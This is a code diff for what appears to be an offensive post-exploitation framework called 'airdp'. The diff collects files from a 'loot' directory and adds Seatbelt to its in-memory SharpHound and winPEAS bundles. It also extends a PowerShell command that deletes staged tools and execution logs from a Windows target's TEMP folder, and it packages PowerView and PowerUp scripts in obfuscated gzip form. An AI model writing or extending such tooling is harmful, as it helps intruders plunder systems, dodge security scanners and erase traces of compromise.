@@ -12,11 +12,21 @@ from .agent import AgentClient
 from .util import BASE, PROJECT_DIR, pid_alive, ps_quote as _ps_quote, read_json, session_dir, write_json_atomic
 
 
-def loot_files():
+def loot_files(max_depth=3):
     d = BASE / "loot"
     if not d.is_dir():
         return []
-    files = [f for f in d.iterdir() if f.is_file()]
+    files = []
+    for f in d.rglob("*"):
+        if not f.is_file():
+            continue
+        try:
+            rel = f.relative_to(d)
+            if len(rel.parts) > max_depth:
+                continue
+        except ValueError:
+            continue
+        files.append(f)
     files.sort(key=lambda x: x.stat().st_mtime, reverse=True)
     return files
 
@@ -35,6 +45,7 @@ def modules_info():
         ("SharpHound zip", tools / "sharphound.zip"),
         ("SharpHound mem zip", tools / "sharphound-mem.zip"),
         ("winPEAS mem zip", tools / "winpeas-mem.zip"),
+        ("Seatbelt mem zip", tools / "seatbelt-mem.zip"),
     ]
     rows = []
     for name, p in items:
@@ -238,11 +249,14 @@ def clean_windows(target, clean_all=False):
         raise RuntimeError("Windows agent is not responding")
     cmd = (
         "$tmp = $env:TEMP; "
-        "Remove-Item -LiteralPath (Join-Path $tmp 'winpeas.exe') -Force -ErrorAction SilentlyContinue; "
-        "Remove-Item -LiteralPath (Join-Path $tmp 'sharphound.zip') -Force -ErrorAction SilentlyContinue; "
-        "Remove-Item -Path (Join-Path $tmp 'sharphound') -Recurse -Force -ErrorAction SilentlyContinue; "
-        "Remove-Item -Path (Join-Path $tmp 'airdp_bh_*') -Recurse -Force -ErrorAction SilentlyContinue; "
+        "foreach ($n in @('winpeas.exe','sharphound.zip','winpeas-mem.zip','sharphound-mem.zip','seatbelt-mem.zip','InvisiShellProfiler.dll')) { "
+        "Remove-Item -LiteralPath (Join-Path $tmp $n) -Force -ErrorAction SilentlyContinue }; "
+        "foreach ($p in @('sharphound','airdp_sharphound','airdp_bh_*','airdp_mem_*','airdp_peas_*')) { "
+        "Remove-Item -Path (Join-Path $tmp $p) -Recurse -Force -ErrorAction SilentlyContinue }; "
         "Get-ChildItem -LiteralPath $tmp -Filter 'airdp_*run.bat' -ErrorAction SilentlyContinue | Remove-Item -Force -ErrorAction SilentlyContinue; "
+        "Get-ChildItem -LiteralPath $tmp -Filter 'airdp_exec_*.txt' -ErrorAction SilentlyContinue | Remove-Item -Force -ErrorAction SilentlyContinue; "
+        "Get-ChildItem -LiteralPath $tmp -Filter 'airdp_helper_*' -ErrorAction SilentlyContinue | Remove-Item -Force -ErrorAction SilentlyContinue; "
+        "Get-ChildItem -LiteralPath $tmp -Filter 'airdp_*.dat' -ErrorAction SilentlyContinue | Remove-Item -Force -ErrorAction SilentlyContinue; "
     )
     if clean_all:
         stage_path = "%TEMP%\\airdp"
@@ -385,6 +399,27 @@ def update_modules():
             results.append(("airdp-native", r.returncode == 0, "rebuild go" if r.returncode == 0 else r.stderr[-200:]))
         except Exception as e:
             results.append(("airdp-native", False, str(e)))
+    try:
+        from .rdp import _write_gz_deterministic
+
+        for name in ("airdp-agentd.exe", "airdp-native.exe"):
+            src = tools / name
+            if src.is_file():
+                _write_gz_deterministic(src, src.with_name(name + ".gz"))
+    except Exception:
+        pass
+    try:
+        from .obfuscate import write_obfuscated_gz
+
+        for name in ("PowerView.ps1", "PowerUp.ps1"):
+            src = tools / "modules" / name
+            if src.is_file():
+                try:
+                    write_obfuscated_gz(src, src.with_name(name + ".gz"))
+                except Exception:
+                    pass
+    except Exception:
+        pass
     try:
         from . import security
 
